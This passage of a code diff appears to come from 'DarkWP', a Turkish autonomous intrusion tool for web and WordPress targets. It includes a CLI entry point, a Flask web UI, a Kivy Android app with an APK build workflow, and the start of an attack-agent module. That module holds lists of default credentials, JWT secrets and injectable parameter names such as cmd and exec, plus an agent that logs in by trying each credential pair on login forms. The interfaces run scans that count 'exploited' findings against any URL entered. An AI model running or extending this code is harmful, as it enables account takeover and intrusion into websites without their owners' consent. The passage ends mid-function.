@@ -1,0 +1,800 @@
+    ap.add_argument("--workers",type=int,default=3); ap.add_argument("--threads",type=int,default=20)
+    ap.add_argument("--timeout",type=int,default=10); ap.add_argument("--max-pages",type=int,default=40)
+    ap.add_argument("--depth",type=int,default=2); ap.add_argument("--max-points",type=int,default=70)
+    ap.add_argument("--max-requests",type=int,default=8000); ap.add_argument("--jitter",type=float,default=0.0)
+    ap.add_argument("--proxy",default=None); ap.add_argument("--oob",default=None); ap.add_argument("--webhook",default=None)
+    ap.add_argument("--header",action="append"); ap.add_argument("--exclude",default=None); ap.add_argument("--skip",default=None)
+    ap.add_argument("--browser",action="store_true"); ap.add_argument("--watch",type=int,default=0)
+    ap.add_argument("--resume",action="store_true"); ap.add_argument("--rediscover",action="store_true"); ap.add_argument("--selftest",action="store_true")
+    ap.add_argument("--interactsh",action="store_true"); ap.add_argument("--epss",action="store_true")
+    ap.add_argument("--max-seconds",type=int,default=0)
+    ap.add_argument("--min-confidence",default=None)
+    ap.add_argument("--hide-info",action="store_true")
+    ap.add_argument("--goal",default=None)
+    ap.add_argument("--profile",default=None)
+    ap.add_argument("--autoinstall",action="store_true"); ap.add_argument("--no-autoinstall",action="store_true")
+    a=ap.parse_args()
+    if a.autoinstall: AUTOINSTALL=True
+    elif a.no_autoinstall: AUTOINSTALL=False
+    a.workers = max(1, min(64, a.workers))
+    a.threads = max(1, min(200, a.threads))
+    print(C.CY+C.BOLD+r"""
+  ____             _  __        __  ____
+ |  _ \  __ _ _ __| |/ /_      / / |  _ \ _ __
+ | | | |/ _` | '__| ' // | /| / /  | |_) | '_ \
+ | |_| | (_| | |  | . \__/ |/ /   |  __/| |_) |
+ |____/ \__,_|_|  |_|\_\    /_/    |_|   | .__/
+        Tam Otonom Sizma v20.0
+"""+C.W)
+    if a.selftest: ok=selftest(); sys.exit(0 if ok else 1)
+    if not a.url and not a.list: ap.error("-u veya -l gerekli")
+    if a.interactsh and not shutil.which("interactsh-client"):
+        print(f"{C.Y}[!] interactsh-client yok -> local OOB (disaridan erisilemez){C.W}")
+    oob=OOB(a.oob,getattr(a,"interactsh",False)); qtable=load_qtable("darkwp_qtable.json"); db=DB("darkwp.sqlite3")
+    if oob.base: print(f"{C.G}OOB: {oob.base}{C.W}")
+    targets=[a.url] if a.url else []
+    if a.list:
+        try:
+            with open(a.list) as f: targets+=[l.strip() for l in f if l.strip() and not l.startswith("#")]
+        except Exception as e: print("[!] hedef listesi:",e)
+    if not targets:
+        print(f"{C.Y}[!] Hedef listesi bos -> cikiliyor{C.W}")
+        return
+    if a.browser and len(targets)>1 and a.workers>1:
+        print(f"{C.Y}[!] --browser + coklu hedef: workers=1 yapildi (RAM){C.W}"); a.workers=1
+    try:
+        if a.watch>0 and len(targets)==1:
+            shared=None
+            if a.browser: shared=BrowserEngine()
+            try:
+                while True:
+                    try: n=do_scan(a,oob,db,targets[0],qtable,browser=shared)
+                    except Exception as e: print("[!] tarama hatasi:",e); n=0
+                    save_qtable(qtable,"darkwp_qtable.json")
+                    print(f"\n{C.Y}[watch] {a.watch}s sonra... Yeni:{n}{C.W}\n"); time.sleep(a.watch)
+            finally:
+                if shared: shared.close()
+        elif len(targets)>1:
+            with ThreadPoolExecutor(max_workers=max(1,a.workers)) as ex:
+                for fu in as_completed([ex.submit(do_scan,a,oob,db,t,qtable) for t in targets]):
+                    try: fu.result()
+                    except Exception as e: print("[!] hedef hatasi:",e)
+            save_qtable(qtable,"darkwp_qtable.json")
+        else:
+            do_scan(a,oob,db,targets[0],qtable); save_qtable(qtable,"darkwp_qtable.json")
+    finally:
+        oob.stop()
+
+if __name__=="__main__":
+    try: main()
+    except KeyboardInterrupt: print("\n[!] Durduruldu.")
+
+===== webapp.py =====
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+# webapp.py v2 — kalici durum, Durdur, ek ayarlar, gecmis
+import os, sys, json, time, glob, threading, argparse
+from flask import Flask, request, jsonify, send_from_directory
+
+BASE=os.path.dirname(os.path.abspath(__file__))
+os.chdir(BASE); sys.path.insert(0,BASE)
+import darkwp as dw
+
+app=Flask(__name__)
+LOCK=threading.Lock()
+LOGS=[]
+STATE={"running":False,"done":False,"error":None,"target":"","findings":[],
+       "summary":{},"reports":[],"errors":[],"started":0}
+LAST_BUS={}
+LASTFILE=os.path.join(BASE,"web_last.json")
+
+def _save_last():
+    try:
+        with LOCK: snap={"state":dict(STATE),"logs":LOGS[-3000:]}
+        with open(LASTFILE,"w",encoding="utf-8") as f: json.dump(snap,f,ensure_ascii=False,default=str)
+    except Exception: pass
+
+def _load_last():
+    try:
+        if os.path.exists(LASTFILE):
+            snap=json.load(open(LASTFILE,encoding="utf-8")); st=snap.get("state") or {}
+            with LOCK:
+                LOGS[:]=list(snap.get("logs") or [])
+                for k in STATE:
+                    if k in st: STATE[k]=st[k]
+            STATE["running"]=False
+    except Exception: pass
+_load_last()
+
+_orig_log=dw.Bus.log
+def _hook_log(self,msg):
+    try:
+        clean=dw.ANSI.sub("",str(msg))
+        with LOCK:
+            LOGS.append(clean)
+            if len(LOGS)>4000: del LOGS[:1000]
+    except Exception: pass
+    _orig_log(self,msg)
+dw.Bus.log=_hook_log
+
+_orig_report=dw.report
+def _hook_report(bus,db):
+    LAST_BUS["bus"]=bus
+    return _orig_report(bus,db)
+dw.report=_hook_report
+
+def run_scan(cfg):
+    try:
+        a=argparse.Namespace(**cfg)
+        oob=dw.OOB(None,False)
+        db=dw.DB(os.path.join(BASE,"darkwp.sqlite3"))
+        qt=dw.load_qtable(os.path.join(BASE,"darkwp_qtable.json"))
+        newc=dw.do_scan(a,oob,db,cfg["url"],qt)
+        try: dw.save_qtable(qt, os.path.join(BASE,"darkwp_qtable.json"))
+        except Exception: pass
+        oob.stop()
+        bus=LAST_BUS.get("bus")
+        if bus:
+            with LOCK:
+                STATE["findings"]=bus.findings
+                STATE["errors"]=[f"{w}: {e}" for w,e in bus.errors][:80]
+                STATE["summary"]={"count":len(bus.findings),
+                    "exploited":sum(1 for f in bus.findings if f.get("exploited")),
+                    "risk":min(100,sum(dw.SCORE.get(f.get("severity",""),0) for f in bus.findings)),
+                    "tech":bus.data.get("tech",[]),"waf":bus.data.get("waf"),
+                    "errors":len(bus.errors),"reqs":bus.req_count,
+                    "new":newc}
+        files=sorted(glob.glob(os.path.join(BASE,"rapor_*")), key=os.path.getmtime)
+        with LOCK:
+            STATE["reports"]=[os.path.basename(f) for f in files[-4:]]
+            STATE["done"]=True
+    except Exception as e:
+        with LOCK:
+            STATE["error"]=str(e)
+    finally:
+        with LOCK:
+            STATE["running"]=False
+        _save_last()
+
+@app.route("/")
+def index(): return HTML
+
+@app.route("/manifest.json")
+def manifest():
+    return jsonify({"name":"DarkWP","short_name":"DarkWP","start_url":"/","display":"standalone",
+                    "background_color":"#111111","theme_color":"#00ffff"})
+
+@app.route("/state")
+def state():
+    with LOCK:
+        total=len(LOGS); snap=dict(STATE)
+    return jsonify({"state":snap,"total":total})
+
+@app.route("/start",methods=["POST"])
+def start():
+    with LOCK:
+        if STATE["running"]:
+            return jsonify({"ok":False,"msg":"Tarama zaten calisiyor"})
+        STATE["running"]=True
+    try:
+        d=request.get_json(force=True) or {}
+        url=(d.get("url") or "").strip()
+        if not url:
+            with LOCK: STATE["running"]=False
+            return jsonify({"ok":False,"msg":"URL bos"})
+        skip=d.get("skip") or "browser,tool"
+        if d.get("browser"):
+            skip=",".join([t for t in skip.split(",") if t.strip() and t.strip().lower()!="browser"])
+        hdr=(d.get("header") or "").strip()
+        cfg={"url":url,"list":None,"header":[hdr] if hdr else None,
+             "workers":1,"threads":int(d.get("threads") or 12),"timeout":int(d.get("timeout") or 10),
+             "max_pages":int(d.get("max_pages") or 25),"depth":int(d.get("depth") or 2),
+             "max_points":int(d.get("max_points") or 40),"max_requests":int(d.get("max_requests") or 2000),
+             "jitter":float(d.get("jitter") or 0.1),"proxy":None,"webhook":None,"oob":None,"exclude":None,
+             "skip":skip or None,"browser":bool(d.get("browser")),"watch":0,
+             "resume":bool(d.get("resume")),"rediscover":False,"selftest":False,
+             "interactsh":False,"epss":bool(d.get("epss")),
+             "max_seconds":int(d.get("max_seconds") or 240),
+             "autoinstall":False,"no_autoinstall":False}
+        with LOCK: LOGS.clear()
+        STATE.update({"done":False,"error":None,"target":url,"findings":[],
+                      "summary":{},"reports":[],"errors":[],"started":time.time()})
+        try: dw.STOP_EVENT.clear()
+        except Exception: pass
+        threading.Thread(target=run_scan,args=(cfg,),daemon=True).start()
+    except Exception as e:
+        with LOCK: STATE["running"]=False
+        return jsonify({"ok":False,"msg":str(e)})
+    return jsonify({"ok":True})
+
+@app.route("/stop",methods=["POST"])
+def stop():
+    try: dw.STOP_EVENT.set()
+    except Exception: pass
+    return jsonify({"ok":True})
+
+@app.route("/logs")
+def logs():
+    since=int(request.args.get("since","0"))
+    with LOCK:
+        chunk=LOGS[since:]; total=len(LOGS)
+        running=STATE["running"]; done=STATE["done"]; error=STATE["error"]
+    return jsonify({"logs":chunk,"total":total,"running":running,
+                    "done":done,"error":error})
+
+@app.route("/result")
+def result():
+    with LOCK: snap=dict(STATE)
+    return jsonify({"findings":snap["findings"],"summary":snap["summary"],"reports":snap["reports"],
+                    "errors":snap["errors"],"running":snap["running"],"done":snap["done"],"error":snap["error"]})
+
+@app.route("/history")
+def history():
+    out=[]
+    for f in sorted(glob.glob(os.path.join(BASE,"rapor_*")), key=os.path.getmtime, reverse=True)[:25]:
+        try: out.append({"name":os.path.basename(f),"size":os.path.getsize(f),"mtime":int(os.path.getmtime(f))})
+        except Exception: pass
+    return jsonify({"files":out})
+
+@app.route("/file/<path:name>")
+def files(name):
+    bn=os.path.basename(name)
+    if not (bn.startswith("rapor_") or bn.startswith("shot_")):
+        return jsonify({"error":"forbidden"}), 403
+    if not os.path.isfile(os.path.join(BASE,bn)):
+        return jsonify({"error":"not found"}), 404
+    return send_from_directory(BASE,bn)
+
+HTML = r'''<!doctype html>
+<html lang="tr"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="theme-color" content="#111"><link rel="manifest" href="/manifest.json">
+<title>DarkWP</title>
+<style>
+ body{font-family:system-ui,Arial,sans-serif;background:#0f1216;color:#e6e6e6;margin:0;padding:12px}
+ h1{color:#00ffff;font-size:20px;margin:6px 0 12px}
+ label{font-size:13px;color:#9ad}
+ input[type=text],input[type=number]{width:100%;box-sizing:border-box;background:#161b22;color:#eee;
+   border:1px solid #2b3440;border-radius:8px;padding:10px;font-size:15px;margin:4px 0 8px}
+ .row{display:flex;gap:8px}.row>div{flex:1}
+ .btnrow{display:flex;gap:8px;margin-top:6px}.btnrow button{flex:1}
+ button{background:#00b3b3;color:#04131a;border:0;border-radius:10px;padding:14px;font-weight:700;font-size:16px}
+ button:disabled{opacity:.45}
+ #stopb{background:#e05555;color:#fff}
+ .chk{display:flex;align-items:center;gap:8px;margin:6px 0;font-size:14px}
+ pre{background:#0b0e12;border:1px solid #22303c;border-radius:8px;padding:10px;height:250px;overflow:auto;
+   white-space:pre-wrap;font-size:12px;line-height:1.35}
+ .card{background:#141a21;border:1px solid #22303c;border-radius:10px;padding:10px;margin-top:12px}
+ table{width:100%;border-collapse:collapse;font-size:12px}
+ th,td{border:1px solid #22303c;padding:6px;text-align:left;vertical-align:top}
+ .Critical{color:#ff4d4d;font-weight:700}.High{color:#ff6b6b}.Medium{color:#f2b632}.Low{color:#4da6ff}.Info{color:#9aa}
+ a{color:#00e0e0}.muted{color:#8a98a8;font-size:12px}
+ details{margin-top:8px}
+</style></head><body>
+<h1>DarkWP — Otonom Pentest</h1>
+<label>Hedef URL</label><input id="url" type="text" placeholder="https://hedef.com">
+<div class="row"><div><label>Threads</label><input id="threads" type="number" value="12"></div>
+<div><label>Max istek</label><input id="max_requests" type="number" value="2000"></div></div>
+<div class="row"><div><label>Max saniye</label><input id="max_seconds" type="number" value="600"></div>
+<div><label>Timeout</label><input id="timeout" type="number" value="10"></div></div>
+<div class="row"><div><label>depth</label><input id="depth" type="number" value="1"></div>
+<div><label>max_points</label><input id="max_points" type="number" value="25"></div></div>
+<div class="row"><div><label>max_pages</label><input id="max_pages" type="number" value="15"></div>
+<div><label>Skip</label><input id="skip" type="text" value="browser,tool"></div></div>
+<label>Header (opsiyonel: Cookie: a=1)</label><input id="header" type="text" placeholder="Cookie: session=abc">
+<div class="chk"><input id="resume" type="checkbox"><span>resume (kaldigin yerden devam)</span></div>
+<div class="chk"><input id="browser" type="checkbox"><span>browser (DOM XSS/flow; kuruluysa)</span></div>
+<div class="chk"><input id="epss" type="checkbox"><span>epss (CVE EPSS zenginlestirme)</span></div>
+<div class="btnrow"><button id="go" onclick="startScan()">Taramayi Baslat</button>
+<button id="stopb" onclick="stopScan()" disabled>Durdur</button></div>
+<div id="status" class="muted" style="margin:8px 0">Hazir.</div>
+<pre id="log">— loglar burada —</pre>
+<div class="card" id="rescard" style="display:none">
+  <div id="summary"></div><div id="reports" style="margin:8px 0"></div>
+  <table id="tbl"><thead><tr><th>Seviye</th><th>Bulgu</th><th>URL</th><th>Nasil</th></tr></thead><tbody></tbody></table>
+  <details id="errbox" style="display:none"><summary>Ajan hatalari</summary><pre id="errtext" style="height:140px"></pre></details>
+</div>
+<div class="card"><b>Gecmis raporlar</b><div id="hist" style="margin-top:6px;font-size:12px"></div></div>
+<script>
+var FIDS=["url","threads","max_requests","max_seconds","depth","max_points","max_pages","timeout","skip","header"];
+var since=0, timer=null;
+function $(id){return document.getElementById(id);}
+function chk(id){return $(id).checked;}
+function val(id){return $(id).value;}
+function saveForm(){var o={};FIDS.forEach(function(i){o[i]=$(i).value;});o.resume=chk("resume");o.browser=chk("browser");o.epss=chk("epss");localStorage.setItem("dw_form2",JSON.stringify(o));}
+function loadForm(){try{var o=JSON.parse(localStorage.getItem("dw_form2")||"{}");FIDS.forEach(function(i){if(o[i]!==undefined)$(i).value=o[i];});["resume","browser","epss"].forEach(function(i){if(o[i]!==undefined)$(i).checked=!!o[i];});}catch(e){}}
+function setRunning(r){$("go").disabled=!!r;$("stopb").disabled=!r;}
+function startPolling(){if(!timer)timer=setInterval(poll,800);}
+async function startScan(){
+ var b={url:val("url"),threads:val("threads"),max_requests:val("max_requests"),max_seconds:val("max_seconds"),
+  depth:val("depth"),max_points:val("max_points"),max_pages:val("max_pages"),timeout:val("timeout"),
+  skip:val("skip"),header:val("header"),resume:chk("resume"),browser:chk("browser"),epss:chk("epss")};
+ if(!b.url){alert("URL gir");return;}
+ saveForm();setRunning(true);$("status").innerText="Tarama baslatiliyor...";$("log").innerText="";
+ $("rescard").style.display="none";since=0;
+ var r=await fetch("/start",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(b)});
+ var j=await r.json(); if(!j.ok){alert(j.msg);setRunning(false);return;} startPolling();
+}
+async function stopScan(){await fetch("/stop",{method:"POST"});$("status").innerText="Durdurma istendi...";}
+async function poll(){
+ var r=await fetch("/logs?since="+since);var j=await r.json();var el=$("log");
+ if(j.logs.length){el.innerText+=j.logs.join("\n")+"\n";since=j.total;el.scrollTop=el.scrollHeight;}
+ if(!j.running&&j.done){clearInterval(timer);timer=null;setRunning(false);$("status").innerText="Bitti.";loadResult();}
+ if(!j.running&&j.error){clearInterval(timer);timer=null;setRunning(false);$("status").innerText="Hata: "+j.error;}
+}
+async function loadResult(){
+ var r=await fetch("/result");var j=await r.json();var s=j.summary||{};
+ $("summary").innerHTML="<b>Bulgu:</b> "+(s.count||0)+" &nbsp; <b>Exploited:</b> "+(s.exploited||0)+
+  " &nbsp; <b>Risk:</b> "+(s.risk||0)+"/100 &nbsp; <b>WAF:</b> "+(s.waf||"-")+" &nbsp; <b>Hata:</b> "+(s.errors||0);
+ $("reports").innerHTML=(j.reports||[]).map(function(f){return "<a href='/file/"+encodeURIComponent(f)+"' target='_blank'>"+f+"</a>";}).join(" &nbsp;|&nbsp; ");
+ var tb=document.querySelector("#tbl tbody");tb.innerHTML="";
+ (j.findings||[]).forEach(function(f){var tr=document.createElement("tr");
+  var td=document.createElement("td"); td.className=f.severity||""; td.textContent=f.severity||""; tr.appendChild(td);
+  td=document.createElement("td"); td.textContent=f.name||""; tr.appendChild(td);
+  td=document.createElement("td"); td.style.fontSize="11px"; td.textContent=f.url||""; tr.appendChild(td);
+  td=document.createElement("td"); td.style.fontSize="11px"; td.textContent=f.how||""; tr.appendChild(td);
+  tb.appendChild(tr);});
+ var er=j.errors||[];
+ if(er.length){$("errtext").innerText=er.join("\n");$("errbox").style.display="block";}else{$("errbox").style.display="none";}
+ $("rescard").style.display="block";
+}
+async function loadHistory(){
+ var r=await fetch("/history");var j=await r.json();
+ $("hist").innerHTML=(j.files||[]).map(function(f){return "<a href='/file/"+encodeURIComponent(f.name)+"' target='_blank'>"+f.name+"</a>";}).join("<br>");
+}
+async function init(){
+ loadForm();
+ try{
+  var r=await fetch("/state");var j=await r.json();var s=j.state||{};
+  if(j.total>0){var lr=await fetch("/logs?since=0");var lj=await lr.json();$("log").innerText=lj.logs.join("\n");since=lj.total;}
+  setRunning(!!s.running);
+  if(s.running){$("status").innerText="Tarama devam ediyor...";startPolling();}
+  else if(s.done){$("status").innerText="Son tarama bitti.";loadResult();}
+  else if(s.error){$("status").innerText="Hata: "+s.error;}
+ }catch(e){}
+ loadHistory();
+}
+window.addEventListener("load",init);
+</script></body></html>'''
+
+if __name__=="__main__":
+    print("DarkWP Web UI v2 -> http://127.0.0.1:5000")
+    app.run(host="127.0.0.1",port=5000,threaded=True)
+
+===== main.py =====
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+# DarkWP v20.0 — Kivy APK arayuzu
+import os, sys, threading, argparse
+BASE = os.path.dirname(os.path.abspath(__file__))
+try: os.chdir(BASE)
+except Exception: pass
+if BASE not in sys.path: sys.path.insert(0, BASE)
+
+import darkwp as dw
+try: dw.AUTOINSTALL = False
+except Exception: pass
+
+from kivy.app import App
+from kivy.clock import Clock
+from kivy.core.window import Window
+from kivy.uix.boxlayout import BoxLayout
+from kivy.uix.gridlayout import GridLayout
+from kivy.uix.textinput import TextInput
+from kivy.uix.button import Button
+from kivy.uix.label import Label
+from kivy.uix.scrollview import ScrollView
+
+Window.clearcolor = (0.06, 0.06, 0.07, 1)
+
+LOGS = []
+STATE = {"running": False, "done": False, "error": None, "findings": [], "summary": {}}
+LAST_BUS = {}
+
+# --- log ve report hook (webapp ile ayni mantik) ---
+try:
+    _orig_log = dw.Bus.log
+    def _hook_log(self, msg):
+        try:
+            clean = dw.ANSI.sub("", str(msg))
+            LOGS.append(clean)
+            if len(LOGS) > 4000: del LOGS[:1000]
+        except Exception: pass
+        _orig_log(self, msg)
+    dw.Bus.log = _hook_log
+except Exception: pass
+
+try:
+    _orig_report = dw.report
+    def _hook_report(bus, db):
+        LAST_BUS["bus"] = bus
+        return _orig_report(bus, db)
+    dw.report = _hook_report
+except Exception: pass
+
+
+def run_scan(cfg):
+    try:
+        a = argparse.Namespace(**cfg)
+        oob = dw.OOB(None, False)
+        db = dw.DB(os.path.join(BASE, "darkwp.sqlite3"))
+        qt = dw.load_qtable(os.path.join(BASE, "darkwp_qtable.json"))
+        newc = dw.do_scan(a, oob, db, cfg["url"], qt)
+        try: dw.save_qtable(qt, os.path.join(BASE, "darkwp_qtable.json"))
+        except Exception: pass
+        try: oob.stop()
+        except Exception: pass
+        bus = LAST_BUS.get("bus")
+        if bus:
+            STATE["findings"] = bus.findings
+            STATE["summary"] = {
+                "count": len(bus.findings),
+                "exploited": sum(1 for f in bus.findings if f.get("exploited")),
+                "risk": min(100, sum(dw.SCORE.get(f.get("severity",""), 0) for f in bus.findings)),
+                "reqs": bus.req_count,
+                "new": newc,
+            }
+        STATE["done"] = True
+    except Exception as e:
+        STATE["error"] = str(e)
+    finally:
+        STATE["running"] = False
+
+
+class Root(BoxLayout):
+    def __init__(self, **kw):
+        super().__init__(orientation="vertical", padding=10, spacing=8, **kw)
+
+        self.add_widget(Label(text="Hedef URL", size_hint=(1, None), height=22, halign="left"))
+        self.url = TextInput(text="https://public-firing-range.appspot.com", multiline=False,
+                             size_hint=(1, None), height=48, font_size=16)
+        self.add_widget(self.url)
+
+        g = GridLayout(cols=4, size_hint=(1, None), height=130, spacing=6)
+        def fld(lbl, val):
+            g.add_widget(Label(text=lbl))
+            ti = TextInput(text=str(val), multiline=False)
+            g.add_widget(ti)
+            return ti
+        self.threads   = fld("Threads", 6)
+        self.maxreq    = fld("Max istek", 1500)
+        self.maxsec    = fld("Max saniye", 600)
+        self.timeout   = fld("Timeout", 15)
+        self.depth     = fld("depth", 1)
+        self.maxpages  = fld("max_pages", 12)
+        self.maxpoints = fld("max_points", 20)
+        self.skip      = fld("Skip", "browser,tool")
+        self.add_widget(g)
+
+        hb = BoxLayout(size_hint=(1, None), height=54, spacing=8)
+        self.btn_start = Button(text="Taramayi Baslat", background_color=(0.0, 0.8, 0.8, 1))
+        self.btn_start.bind(on_release=self.on_start)
+        self.btn_stop = Button(text="Durdur", background_color=(0.9, 0.25, 0.25, 1))
+        self.btn_stop.bind(on_release=self.on_stop)
+        hb.add_widget(self.btn_start); hb.add_widget(self.btn_stop)
+        self.add_widget(hb)
+
+        self.status = Label(text="Hazir.", size_hint=(1, None), height=26, halign="left")
+        self.add_widget(self.status)
+
+        self.logbox = Label(text="", size_hint=(1, 1), halign="left", valign="top",
+                            font_size=12, color=(0.85, 0.85, 0.85, 1))
+        sv = ScrollView()
+        sv.add_widget(self.logbox)
+        self.add_widget(sv)
+
+        Clock.schedule_interval(self.refresh, 0.5)
+
+    def on_start(self, *a):
+        if STATE.get("running"): return
+        url = (self.url.text or "").strip()
+        if not url:
+            self.status.text = "URL bos!"; return
+        try: dw.STOP_EVENT.clear()
+        except Exception: pass
+        STATE.update({"running": True, "done": False, "error": None, "summary": {}, "findings": []})
+        LOGS.clear()
+        cfg = {
+            "url": url, "list": None, "header": None, "workers": 1,
+            "threads": int(self.threads.text or 6),
+            "timeout": int(self.timeout.text or 15),
+            "max_pages": int(self.maxpages.text or 12),
+            "depth": int(self.depth.text or 1),
+            "max_points": int(self.maxpoints.text or 20),
+            "max_requests": int(self.maxreq.text or 1500),
+            "max_seconds": int(self.maxsec.text or 600),
+            "jitter": 0, "proxy": None, "webhook": None,
+            "exclude": None, "epss": False,
+            "skip": (self.skip.text or "browser,tool"),
+            "resume": False, "rediscover": False, "browser": False,
+            "watch": 0, "autoinstall": False, "no_autoinstall": True,
+        }
+        self.status.text = "Tarama basladi..."
+        threading.Thread(target=run_scan, args=(cfg,), daemon=True).start()
+
+    def on_stop(self, *a):
+        try: dw.STOP_EVENT.set()
+        except Exception: pass
+        self.status.text = "Durduruluyor..."
+
+    def refresh(self, dt):
+        if LOGS:
+            self.logbox.text = "\n".join(LOGS[-400:])
+        if not STATE.get("running"):
+            if STATE.get("error"):
+                self.status.text = "HATA: " + str(STATE["error"])[:120]
+            elif STATE.get("done"):
+                s = STATE.get("summary") or {}
+                self.status.text = (f"Bitti | Bulgu:{s.get('count',0)} "
+                                    f"Exploited:{s.get('exploited',0)} "
+                                    f"Risk:{s.get('risk',0)}/100 Istek:{s.get('reqs',0)}")
+
+
+class DarkWPApp(App):
+    def build(self):
+        self.title = "DarkWP v20.0"
+        return Root()
+
+
+if __name__ == "__main__":
+    DarkWPApp().run()
+
+===== buildozer.spec =====
+[app]
+title = DarkWP
+package.name = darkwp
+package.domain = org.darkwp
+source.dir = .
+source.include_exts = py,kv,png,jpg,jpeg,atlas,json,txt,md,html,css
+source.exclude_dirs = bin,.git,__pycache__,build,.buildozer
+source.exclude_patterns = v20part_*,v20_kod.txt,*.bak,*.bak2,*.bak3,*.bak4,*.sqlite3,rapor_*,darkwp_log_*.log,web_last.json,fix_*.py,repair_*.py,*.zip,*.apk,empty.txt
+version = 20.0
+requirements = python3,kivy==2.3.0,requests
+orientation = portrait
+fullscreen = 0
+android.permissions = INTERNET
+android.api = 34
+android.minapi = 24
+android.archs = arm64-v8a
+android.accept_sdk_license = True
+android.build_tools_version = 34.0.0
+p4a.bootstrap = sdl2
+p4a.branch = v2024.01.21
+
+[buildozer]
+log_level = 2
+warn_on_root = 1
+
+===== .github/workflows/android.yml =====
+name: Android APK
+on:
+  push:
+    branches: [ main, master ]
+  workflow_dispatch:
+
+jobs:
+  build:
+    runs-on: ubuntu-22.04
+    timeout-minutes: 90
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.11"
+      - name: Sistem bagimliliklari
+        run: |
+          sudo apt-get update
+          sudo apt-get install -y git zip unzip wget openjdk-17-jdk \
+            autoconf libtool pkg-config zlib1g-dev libncurses5-dev libncursesw5-dev \
+            libtinfo5 cmake libffi-dev libssl-dev
+      - name: Buildozer kur
+        run: |
+          python -m pip install --upgrade pip
+          pip install buildozer cython==0.29.36
+      - name: Gradle 8.10.2 kur (runner 9.x AGP uyumsuzlugu icin)
+        run: |
+          cd "$HOME"
+          if [ ! -d "$HOME/gradle-8.10.2" ]; then
+            wget -q https://services.gradle.org/distributions/gradle-8.10.2-bin.zip -O gradle.zip
+            unzip -q gradle.zip
+          fi
+          echo "GRADLE_HOME=$HOME/gradle-8.10.2" >> $GITHUB_ENV
+          echo "$HOME/gradle-8.10.2/bin" >> $GITHUB_PATH
+      - name: Android SDK hazirla (build-tools 34.0.0)
+        run: |
+          SDK="$HOME/.buildozer/android/platform/android-sdk"
+          mkdir -p "$HOME/.buildozer/android/platform"
+          cd "$HOME/.buildozer/android/platform"
+          wget -q https://dl.google.com/android/repository/commandlinetools-linux-6514223_latest.zip -O cmdline.zip
+          rm -rf "$SDK" && mkdir -p "$SDK"
+          unzip -q cmdline.zip -d "$SDK"
+          yes | "$SDK/tools/bin/sdkmanager" --sdk_root="$SDK" --licenses >/dev/null || true
+          yes | "$SDK/tools/bin/sdkmanager" --sdk_root="$SDK" "platform-tools" "platforms;android-34" "build-tools;34.0.0" >/dev/null
+          ls "$SDK/build-tools"
+      - name: APK uret (debug)
+        run: |
+          export JAVA_HOME=${JAVA_HOME_17_X64:-/usr/lib/jvm/temurin-17-jdk-amd64}
+          export GRADLE_HOME="$HOME/gradle-8.10.2"
+          export PATH="$JAVA_HOME/bin:$GRADLE_HOME/bin:$PATH"
+          unset GRADLE_OPTS GRADLE_USER_HOME
+          echo "=== JAVA_HOME=$JAVA_HOME ==="
+          echo "=== GRADLE_HOME=$GRADLE_HOME ==="
+          java -version
+          javac -version
+          gradle --version
+          buildozer -v android debug
+      - name: APK upload
+        uses: actions/upload-artifact@v4
+        with:
+          name: darkwp-apk
+          path: bin/*.apk
+
+===== agents/tier1.py =====
+# agents/tier1.py — DarkWP Tier-1 eklentileri
+import sys, re, json, time
+from urllib.parse import urlparse, urljoin, urlsplit, urlunsplit
+
+dw = sys.modules.get("darkwp") or sys.modules.get("__main__")
+Agent = dw.Agent
+
+def _root(bus):
+    return getattr(bus, "root", None) or (urlparse(bus.target).scheme + "://" + bus.host)
+
+def _hidden(html):
+    d = {}
+    for m in re.finditer(r"<input[^>]+>", html or "", re.I):
+        tag = m.group(0)
+        nm = re.search(r'name=["\']([^"\']+)["\']', tag, re.I)
+        tp = re.search(r'type=["\']([^"\']+)["\']', tag, re.I)
+        vl = re.search(r'value=["\']([^"\']*)["\']', tag, re.I)
+        if nm and tp and tp.group(1).lower() == "hidden":
+            d[nm.group(1)] = vl.group(1) if vl else ""
+    return d
+
+EXTRA_CREDS = [("admin","admin"),("admin","password"),("admin","123456"),("admin","admin123"),
+    ("admin","admin@123"),("admin","password123"),("administrator","administrator"),
+    ("root","root"),("root","toor"),("root","123456"),("test","test"),("user","user"),
+    ("admin","12345"),("admin","qwerty"),("admin","letmein"),("admin","welcome"),
+    ("demo","demo"),("guest","guest"),("manager","manager"),("webmaster","webmaster")]
+EXTRA_SECRETS = ["secret","password","123456","jwt","key","changeme","supersecret","test","admin",
+    "s3cr3t","token","qwerty","letmein","123456789","jwtsecret","mysecret","dev","development",
+    "your-256-bit-secret","secretkey","private","api","auth","access","changeme123","pass"]
+EXTRA_PARAMS = ["debug","trace","test","mode","env","admin","is_admin","role","redirect_uri",
+    "next","continue","return","dest","url","uri","file","filename","path","dir","folder",
+    "page","view","template","include","load","read","data","json","xml","format","output",
+    "callback","cb","q","query","search","s","filter","sort","order","limit","offset","id",
+    "user","username","email","password","pass","token","key","apikey","api_key","secret",
+    "cmd","exec","command","ping","host","ip","domain","site","src","image","img","video",
+    "doc","download","export","import","lang","locale","currency","price","count","num"]
+
+class AuthSessionAgent(Agent):
+    name = "AuthSessionAgent"
+    handles = ["authsess"]
+    def discover(self, bus, http):
+        for lf in bus.login_forms[:3]:
+            bus.add_candidate({"type":"authsess","url":lf["url"],"form":lf,"score":8})
+    def _try_login(self, bus, http, lf, u, p):
+        try:
+            page = http.request(lf["url"])
+            hidden = _hidden(page.text) if page else {}
+            data = dict(lf.get("data") or {})
+            data.update(hidden)
+            if lf.get("user"): data[lf["user"]] = u
+            if lf.get("pw"): data[lf["pw"]] = p
+            if (lf.get("method") or "GET").upper() == "GET":
+                r = http.request(lf["url"], "GET", params=data)
+            else:
+                r = http.request(lf["url"], "POST", data=data)
+            if not r: return False, r
+            body = (r.text or "").lower()
+            good = ["logout","dashboard","welcome","hosgeldin","sign out","my account","profile","panel"]
+            bad = ["invalid","incorrect","wrong","failed","try again","not found","hatali","yanlis"]
+            if any(w in body for w in good): return True, r
+            if any(w in body for w in bad): return False, r
+            urls = (r.url or "").lower()
+            if any(k in urls for k in ("dashboard","account","profile","panel","admin")) and "login" not in urls and "signin" not in urls:
+                return True, r
